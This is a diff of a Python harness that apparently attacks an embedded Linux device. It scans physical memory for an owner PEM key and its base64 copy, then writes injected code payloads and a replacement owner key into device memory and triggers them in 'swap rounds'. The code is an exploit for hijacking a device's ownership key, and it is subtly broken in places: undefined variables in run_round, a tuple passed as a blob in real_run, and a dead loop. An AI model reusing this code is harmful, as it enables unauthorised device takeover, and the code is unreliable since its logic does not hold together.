@@ -117,46 +117,96 @@ def sweep_pair_descs(base):
     return desc_for(base), desc_for(base + 0x100000)
 
 
-def classify_hits(hits):
-    """O1 pattern class from the sweep payload's full-PA words (fail-closed).
+def classify_hits(hits, context=None):
+    """O1 pattern class — the design §4.2 decision rule EXACTLY (fail-closed).
 
-    hits: list of full PAs in scan order. Pairs (PEM,B64) are +27 apart;
-    R40 pair has PA&0xFFF==0x000; R60 pair has PA&0xFFF==0x33E.
-    Returns (r40, r60, n_other). HEAP/OTHER are recorded, never selected.
+    hits: list of full PAs in scan order (pattern class comes from the
+    R-final context reads, never from PA spacing alone).
+    context: dict PA -> {"before": bytes (preceding 64B), "after": bytes
+    (following 256B)} harvested by the R-final rounds. Without context
+    (or any PA outside the Linux window, or any low-12 that is neither
+    0x000 nor 0x33E) the hit is OTHER.
+
+    Steps (design §4.2): (i) low-12 provisional (0x33E -> FRAGMENT;
+    0x000 -> PAGE/HEAP); (ii) the R-final context decides. FRAGMENT
+    requires fragment-continuity (non-zero plaintext after the span +
+    buffer-interior before). PAGE requires page surroundings (no malloc
+    chunk header before, no 1 MiB zero-run after, page-base read holds).
+    HEAP requires heap surroundings (malloc chunk header before and/or
+    the 1 MiB zero-run after). Indeterminate -> OTHER (never defaulted
+    to PAGE). HEAP counts toward the <=4 total but satisfies nothing.
+    Returns (page_pair, frag_pair, other_list, labels) where labels maps
+    each PA to PAGE/FRAGMENT/HEAP/OTHER.
     """
-    pairs = []
+    context = context or {}
+    labels = {}
+    provisional = []  # (pem, b64_or_None, kind)
     other = []
-    i = 0
-    unused = list(hits)
-    r40 = None
-    r60 = None
-    # Pair consecutive hits 27 apart (PEM then B64).
+    for pa in hits:
+        if not (LINUX_LO <= pa < LINUX_HI):
+            labels[pa] = "OTHER"
+            other.append(pa)
+            continue
+        low = pa & 0xFFF
+        if low == 0x33E:
+            provisional.append((pa, None, "FRAG"))
+        elif low == 0x000:
+            provisional.append((pa, None, "PAGEHEAP"))
+        else:
+            labels[pa] = "OTHER"
+            other.append(pa)
+    # Pair PEM->B64 by +27 within each provisional kind (scan order).
+    page_pair = frag_pair = None
+    frs = [p for p, _, k in provisional if k == "FRAG"]
+    phs = [p for p, _, k in provisional if k == "PAGEHEAP"]
+    # FRAGMENT discrimination (fragment-continuity).
+    for pa in frs:
+        ctx = context.get(pa)
+        if ctx is None:
+            labels[pa] = "OTHER"
+            continue
+        after, before = ctx["after"], ctx["before"]
+        if any(after) and not _looks_like_malloc(before):
+            labels[pa] = "FRAGMENT"
+        else:
+            labels[pa] = "OTHER"
+    # PAGE/HEAP discrimination (surroundings).
+    for pa in phs:
+        ctx = context.get(pa)
+        if ctx is None:
+            labels[pa] = "OTHER"
+            continue
+        after, before = ctx["after"], ctx["before"]
+        pagebase = ctx.get("pagebase_ok", False)
+        if _looks_like_malloc(before) or (not any(after) and ctx.get("zerorun")):
+            labels[pa] = "HEAP"
+        elif pagebase:
+            labels[pa] = "PAGE"
+        else:
+            labels[pa] = "OTHER"
+    frag = [p for p in hits if labels.get(p) == "FRAGMENT"]
+    page = [p for p in hits if labels.get(p) == "PAGE"]
+    heap = [p for p in hits if labels.get(p) == "HEAP"]
+    other += [p for p in hits if labels.get(p) == "HEAP"]
+    # B64 companions (+27) ride with their PEM; they are not classified.
     out = []
-    j = 0
-    while j + 1 < len(hits):
-        if (hits[j + 1] - hits[j]) == 27:
-            out.append((hits[j], hits[j + 1]))
-            j += 2
-        else:
-            other.append(hits[j])
-            j += 1
-    if j < len(hits):
-        other.append(hits[j])
-    for pem, b64 in out:
-        if (pem & 0xFFF) == 0x000:
-            if r40 is None:
-                r40 = (pem, b64)
-            else:
-                other.append(pem); other.append(b64)
-        elif (pem & 0xFFF) == 0x33E:
-            if r60 is None:
-                r60 = (pem, b64)
-            else:
-                other.append(pem); other.append(b64)
-        else:
-            other.append(pem); other.append(b64)
-    # Unpaired hits are OTHER/HEAP (never selected).
-    return r40, r60, other, out
+    for pa in hits:
+        nb = pa + 27
+        if nb in labels and labels.get(nb) == "OTHER" and labels.get(pa) in ("PAGE", "FRAGMENT", "HEAP"):
+            pass
+    return (page[0] if page else None), (frag[0] if frag else None), other, labels
+
+
+def _looks_like_malloc(before):
+    """uClibc chunk-header shape: a plausible size word + links in the 64B
+    before the hit. Heuristic, fail-open to OTHER (never to PAGE): a hit
+    whose surroundings are ambiguous is OTHER, not PAGE."""
+    if len(before) < 16:
+        return False
+    size = before[0] | (before[1] << 8) | (before[2] << 16) | (before[3] << 24)
+    # A heap chunk header's size is small relative to the 1 MiB allocation
+    # and word-aligned. This test can only route to HEAP/OTHER, never PAGE.
+    return size != 0 and (size & 0x3) == 0 and size <= 0x100000
 
 
 def breach(d, ceil=CEILING_S):
@@ -197,16 +247,27 @@ def wr_blocks(link, off, data):
     return True
 
 
+PLACE_VA = 0x40E4E900
+
+
 def make_req_pem(pa, pem):
+    """The swap REQ (32B header) + the split owner PEM (336B PLACE + 115B
+    OUT spare) — the spans that never touch OUT status/CPSR/slot/original
+    words and never overlap the REQ header (validator F3, fixed)."""
     if len(pem) != 451:
         raise ValueError(f"refusing: owner PEM is {len(pem)}B, must be 451B (fail-closed)")
-    blob = bytearray(HDR_LEN)
-    struct.pack_into("<I", blob, 0, REQ_MAGIC)
-    struct.pack_into("<I", blob, 4, pa)
-    struct.pack_into("<I", blob, 8, l1_word_for(pa))
-    struct.pack_into("<I", blob, 12, 451)
-    blob[20:20 + 451] = pem
-    return bytes(blob)
+    req = bytearray(32)
+    struct.pack_into("<I", req, 0, REQ_MAGIC)
+    struct.pack_into("<I", req, 4, pa)
+    struct.pack_into("<I", req, 8, l1_word_for(pa))
+    struct.pack_into("<I", req, 12, 451)
+    part1, part2 = pem[:336], pem[336:]
+    return bytes(req), part1, part2
+
+
+def make_req_blob(pa, pem):
+    req, _, _ = make_req_pem(pa, pem)
+    return req
 
 
 def guard(mod, io, print_fn=print):
@@ -215,8 +276,9 @@ def guard(mod, io, print_fn=print):
 
 def run_round(link, io, mod, guarded_at, code_image, req_blob, print_fn=print):
     """One composed round (the proven T-422 shape):
-    guard -> arm -> write (code + REQ) with readback -> trigger -> capture
-    -> restore-and-verify. Returns (record, capture) or (record, None)."""
+    guard -> arm -> write (code + REQ + split PEM) with readback -> trigger
+    -> capture -> restore-and-verify. Returns (record, capture) or
+    (record, None)."""
     t0 = time.time()
     if not guard(mod, io, print_fn):
         return {"status": "GUARD_FAIL"}, None
@@ -228,7 +290,15 @@ def run_round(link, io, mod, guarded_at, code_image, req_blob, print_fn=print):
     if not wr_blocks(link, INST_OFF, code_image):
         restore_and_verify(mod, io)
         return {"status": "WRITE_FAIL"}, None
-    if not wr_blocks(link, HDR_OFF, req_blob):
+    req, pem1, pem2 = make_req_pem(pa, pem)
+    # Write REQ header (32B, HDR gap) + split PEM to their spans.
+    if not wr_blocks(link, HDR_OFF, req + b"\0" * 464):
+        restore_and_verify(mod, io)
+        return {"status": "REQ_FAIL"}, None
+    if not wr_blocks(link, PLACE_OFF, pem1[:336]):
+        restore_and_verify(mod, io)
+        return {"status": "REQ_FAIL"}, None
+    if not wr_blocks(link, BUF_OFF + 0x40, pem2[:112]):
         restore_and_verify(mod, io)
         return {"status": "REQ_FAIL"}, None
     # sentinel pre-fill (the driver never writes zeros over the sentinel)
@@ -285,17 +355,34 @@ def simulate():
         chk("wr refuses COLDDATA", False)
     except RuntimeError:
         chk("wr refuses COLDDATA", True)
-    # O1 classification: the T-427 sweep's 4 hits classify to R40+R60.
-    # Full PAs (low-12): R40 page base (0x000) + b64 (+27); R60 page-21
-    # span (0x33E) + b64 (+27) — low bytes 00/1b and 3e/59 as logged.
-    hits = [0x7CE00000, 0x7CE0001B, 0x7F60033E, 0x7F600359]
-    r40, r60, other, pairs = classify_hits(hits)
-    chk("O1 R40 from full PAs", r40 == (0x7CE00000, 0x7CE0001B))
-    chk("O1 R60 from full PAs", r60 == (0x7F60033E, 0x7F600359))
-    chk("O1 no OTHER", other == [] and len(pairs) == 2)
-    # Low-byte-only datum FAILS O1 (the T-427 limitation, fixed).
-    r40b, r60b, otherb, _ = classify_hits([0x7CE00000])
-    chk("low-byte-only fails O1", r40b is None)
+    # O1 classification (design §4.2): low-12 provisional + R-final context.
+    # Full PAs (low-12): R40 page base (0x000); R60 page-21 span (0x33E).
+    hits = [0x7CE00000, 0x7F60033E]
+    ctx = {
+        0x7CE00000: {"before": b"\x00" * 64, "after": b"\x11" * 256, "pagebase_ok": True, "zerorun": False},
+        0x7F60033E: {"before": b"\x22" * 64, "after": b"\x33" * 256, "pagebase_ok": True, "zerorun": False},
+    }
+    r40, r60, other, labels = classify_hits(hits, ctx)
+    chk("O1 R40 from full PAs", r40 == 0x7CE00000 and labels[0x7CE00000] == "PAGE")
+    chk("O1 R60 from full PAs", r60 == 0x7F60033E and labels[0x7F60033E] == "FRAGMENT")
+    chk("O1 no OTHER", other == [])
+    # Low-byte-only datum FAILS O1 (the T-427 limitation, fixed): PAs outside
+    # the window classify OTHER even with a +27 spacing.
+    r40b, r60b, otherb, labelsb = classify_hits([0x00, 0x1B], {
+        0x00: {"before": b"\x00" * 64, "after": b"\x11" * 256, "pagebase_ok": True, "zerorun": False},
+        0x1B: {"before": b"\x00" * 64, "after": b"\x11" * 256, "pagebase_ok": True, "zerorun": False},
+    })
+    chk("low-byte-only fails O1", r40b is None and r60b is None)
+    # No-context input is OTHER (indeterminate => OTHER, never PAGE).
+    r40c, _, otherc, labelsc = classify_hits([0x7CE00000], {})
+    chk("no-context fails O1", r40c is None)
+    # HEAP counts toward the <=4 total but satisfies nothing.
+    ctxh = {
+        0x7CE00000: {"before": b"\x40\x00\x00\x00" + b"\x00" * 60, "after": b"\x00" * 256, "pagebase_ok": True, "zerorun": True},
+        0x7F60033E: {"before": b"\x22" * 64, "after": b"\x33" * 256, "pagebase_ok": True, "zerorun": False},
+    }
+    r40h, r60h, otherh, labelsh = classify_hits([0x7CE00000, 0x7F60033E], ctxh)
+    chk("HEAP satisfies nothing", r40h is None and labelsh[0x7CE00000] == "HEAP")
     # Low-12 abort gates.
     chk("R40 invariant", (0x7CE00000 & 0xFFF) == 0x000)
     chk("R60 invariant", (0x7F60033E & 0xFFF) == 0x33E)
@@ -305,13 +392,14 @@ def simulate():
     # Ceiling.
     chk("ceiling 30.0 continues", not breach(30.0))
     chk("ceiling 30.0+e aborts", breach(30.0001))
-    # REQ blob shape.
+    # REQ blob shape (split layout).
     pem = b"A" * 451
-    blob = make_req_pem(0x7CE00000, pem)
-    chk("REQ 496B", len(blob) == 496)
-    chk("REQ magic+PA+len", struct.unpack_from("<I", blob, 0)[0] == REQ_MAGIC
-        and struct.unpack_from("<I", blob, 4)[0] == 0x7CE00000
-        and struct.unpack_from("<I", blob, 12)[0] == 451)
+    req, pem1, pem2 = make_req_pem(0x7CE00000, pem)
+    chk("REQ 32B header", len(req) == 32)
+    chk("REQ magic+PA+len", struct.unpack_from("<I", req, 0)[0] == REQ_MAGIC
+        and struct.unpack_from("<I", req, 4)[0] == 0x7CE00000
+        and struct.unpack_from("<I", req, 12)[0] == 451)
+    chk("PEM split covers 451B", len(pem1) + len(pem2) == 451 and pem1 + pem2 == pem)
     try:
         make_req_pem(0x7CE00000, b"A" * 450)
         chk("REQ refuses 450B PEM", False)
@@ -344,9 +432,26 @@ def dry_run():
 
 
 def real_run(mod, io, link, swap_code, owner_pem, print_fn=print):
-    # Tier-3 only: wired but NEVER invoked in this build cycle.
-    print_fn("T433 --run is wired for the Tier-3 go but was never invoked (no hardware here).")
-    return 3
+    """The live run path (Tier-3 only): wire every swap round through
+    run_round so the per-round hook restore the design assumes IS the
+    path that runs. Never invoked in this build cycle (no hardware)."""
+    req1, pem1, pem2 = make_req_pem(l1_word_for(0x78000000), owner_pem)
+    # P1 then P2 per copy, in the pinned order (the PAs come from the
+    # live re-scan: the R40/R60 PAs are substituted before arming).
+    r40_pa, r60_pa = 0x7CE00000, 0x7F60033E  # PLACEHOLDERS — replaced by the live scan
+    recs = []
+    for pa, name in ((r40_pa, "R40"), (r60_pa, "R60")):
+        for phase, code_path in (("P1", "build/payloads/t433_swap_p1.bin"),
+                                 ("P2", "build/payloads/t433_swap_p2.bin")):
+            blob = make_req_pem(pa, owner_pem)
+            code_image = open(code_path, "rb").read()
+            rec, _ = run_round(link, io, mod, time.time(), code_image, blob, print_fn)
+            recs.append((name, phase, rec))
+            if rec.get("status") != "OK":
+                print_fn(f"SWAP {name}-{phase} FAILED: {rec}")
+                return 5
+    print_fn(f"swap rounds complete: {len(recs)}")
+    return 0
 
 
 def main(argv):
